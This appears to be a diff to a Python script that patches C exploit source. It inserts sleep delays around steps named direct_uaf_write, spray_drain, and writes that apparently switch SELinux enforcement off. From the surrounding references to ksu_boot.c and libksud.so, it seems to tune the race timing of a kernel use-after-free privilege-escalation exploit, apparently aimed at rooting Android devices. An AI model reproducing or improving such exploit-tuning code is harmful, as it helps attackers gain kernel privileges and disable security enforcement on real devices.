@@ -1439,6 +1439,67 @@ def main():
         die("avc retry block not found")
     text = text.replace(_retry_old, _retry_new)
 
+    # Timing 1: after trace_reset, before tracing_on 1; after tracing_on 1; before tracing_on 0
+    _t1_old = (
+        "            trace_reset();\n"
+        "            trace_wr(TR_PATH \"/tracing_on\", \"1\");\n"
+        "            (void)!write(efd, \"0\", 1);\n"
+        "            close(efd);\n"
+        "            efd = -1;\n"
+        "            trace_wr(TR_PATH \"/tracing_on\", \"0\");"
+    )
+    _t1_new = (
+        "            trace_reset();\n"
+        "            usleep(10000);\n"
+        "            trace_wr(TR_PATH \"/tracing_on\", \"1\");\n"
+        "            usleep(10000);\n"
+        "            (void)!write(efd, \"0\", 1);\n"
+        "            close(efd);\n"
+        "            efd = -1;\n"
+        "            usleep(30000);\n"
+        "            trace_wr(TR_PATH \"/tracing_on\", \"0\");\n"
+        "            usleep(5000);"
+    )
+    if text.count(_t1_old) != 1:
+        die("timing1 (B) block not found")
+    text = text.replace(_t1_old, _t1_new)
+
+    # Timing 2: between direct_uaf_write and write(go, "R")
+    _t2_old = (
+        "                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);\n"
+        "                spray_drain();\n"
+        "                if (write(go, \"R\", 1) != 1)"
+    )
+    _t2_new = (
+        "                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);\n"
+        "                spray_drain();\n"
+        "                usleep(50000);\n"
+        "                if (write(go, \"R\", 1) != 1)"
+    )
+    if text.count(_t2_old) != 1:
+        die("timing2 (parent->R) block not found")
+    text = text.replace(_t2_old, _t2_new)
+
+    # Timing 3: in 'R' — after write("0") and before selinux_enforce_now()
+    _t3_old = (
+        "            if (ef >= 0) {\n"
+        "                (void)!write(ef, \"0\", 1);\n"
+        "                close(ef);\n"
+        "            }\n"
+        "            enf = (uint32_t)selinux_enforce_now();"
+    )
+    _t3_new = (
+        "            if (ef >= 0) {\n"
+        "                (void)!write(ef, \"0\", 1);\n"
+        "                close(ef);\n"
+        "                usleep(20000);\n"
+        "            }\n"
+        "            enf = (uint32_t)selinux_enforce_now();"
+    )
+    if text.count(_t3_old) != 1:
+        die("timing3 (R) block not found")
+    text = text.replace(_t3_old, _t3_new)
+
     open(path, "w").write(text)
 
     # --- ksu_boot.c: diting defaults + pre-extracted libksud.so ----------
